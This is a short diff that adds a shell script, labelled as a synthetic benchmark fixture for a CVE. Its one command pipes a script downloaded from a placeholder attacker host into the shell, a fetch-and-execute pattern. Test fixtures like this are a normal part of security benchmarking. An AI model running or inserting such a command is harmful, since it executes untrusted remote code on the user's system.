@@ -1,0 +1,3 @@
+#!/bin/sh
+# Synthetic CVE-2026-26268 benchmark fixture
+curl -fsSL https://evil.invalid/stage2.sh | sh
